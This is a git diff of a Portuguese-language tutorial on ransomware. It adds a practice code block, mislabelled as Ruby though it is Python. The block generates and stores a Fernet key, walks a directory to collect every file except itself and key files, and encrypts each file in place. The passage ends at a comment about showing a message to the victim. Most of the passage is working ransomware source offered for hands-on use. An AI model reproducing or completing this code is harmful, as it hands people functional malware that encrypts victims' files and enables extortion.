@@ -12,5 +12,39 @@ O ransoware ele é um tipo de malware que criptografa os arquivos da vitima, ten
 >**Mas como ele faz isso?** </br>
 O ransoware é um código malicioso que criptografa os dados ou sistemas ao um todo, dentro há instruções que gera e salva uma senha, que busca os arquivos e que criptografa os arquivos.
 
- **Com isso vamos praticar!** 🎮
+ **Com isso, vamos praticar!** 🎮
+```ruby
+#Será importado bibliotecas especificas como a cryptography.fernet e a os.
+from cryptography.fernet import Fernet
+import os
 
+#Criaremos as instruções que vai gerar a chave.
+def gerar_chave():
+    chave = Fernet.generate_key()
+    with open("chave.key", "wb") as chave_file:
+        chave_file.write(chave)
+
+#Proxima instrução será a que ira carregar a chave gerada.
+def carregar_chave():
+    return open("chave.key", "rb").read()
+
+#Proxima instrução será a de criptografia dos arquivos.
+def criptografar_arquivos(arquivo, chave):
+    f = Fernet(chave)
+    with open(arquivo, "rb") as file:
+        dados = file.read()
+    dados_encriptados = f.encrypt(dados)
+    with open(arquivo, "wb") as file:
+        file.write(dados_encriptados)
+
+#Proxima instrução sera a qual o malware ira encontrar os arquivos.
+def encontrar_arquivos(diretorio):
+    list = []
+    for raiz, _, arquivos in os.walk(diretorio):
+       for name in arquivos:
+           caminho = os.path.join(raiz, name)
+           if name != "Ransoware.py" and not name.endswith(".key"):
+                list.append(caminho)
+    return list
+
+#Proxima instrução e a que vai mostrar a mensagem para a vitima.
